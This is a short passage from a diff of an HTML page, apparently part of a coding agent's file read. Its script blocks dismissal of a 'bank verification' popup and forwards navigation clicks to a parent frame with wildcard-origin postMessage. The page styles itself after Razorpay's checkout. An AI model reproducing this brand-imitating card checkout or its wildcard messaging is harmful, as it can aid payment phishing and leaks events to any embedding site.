+   535→   894→      }, '*');
+   536→   895→    });
+   537→   896→  }
+   538→   897→
+   539→   898→  // Click on backdrop does NOT close the popup — the user must click Continue
+   540→   899→  // (unlike the old RBI popup which could be dismissed). This prevents the user
+   541→   900→  // from bypassing the bank verification step.
+   542→   901→}
+   543→   902→
+   544→   903→// ===== Handle back + close buttons =====
+   545→   904→document.addEventListener('click', (e) => {
+   546→   905→  const backBtn = e.target.closest('[data-testid="nav-back"]');
+   547→   906→  if (backBtn) {
+   548→   907→    e.preventDefault();
+   549→   908→    e.stopPropagation();
+   550→   909→    parent.postMessage({ type: 'rzp-card-back', sessionId: sessionId }, '*');
+   551→   910→  }
+   552→   911→  
+   553→   912→  const closeBtn = e.target.closest('[data-testid="checkout-close"]');
+   554→   913→  if (closeBtn) {
+   555→   914→    e.preventDefault();
+   556→   915→    e.stopPropagation();
+   557→   916→    parent.postMessage({ type: 'rzp-card-close', sessionId: sessionId }, '*');
+   558→   917→  }
+   559→   918→});
+   560→   919→</script>
+   561→   920→<!-- ===== Razorpay-style language picker + i18n (RZP pages only) ===== -->
+   562→   921→<script src="/rzp-i18n.js"></script>
+   563→   922→<script>
+   564→   923→ RZP_I18N.init({ bindButton: false });
+   565→   924→</script>
+   566→   925→</body>
+   567→
+   568→[showing lines 360-925 of 927; use offset=926 with limit to continue reading]
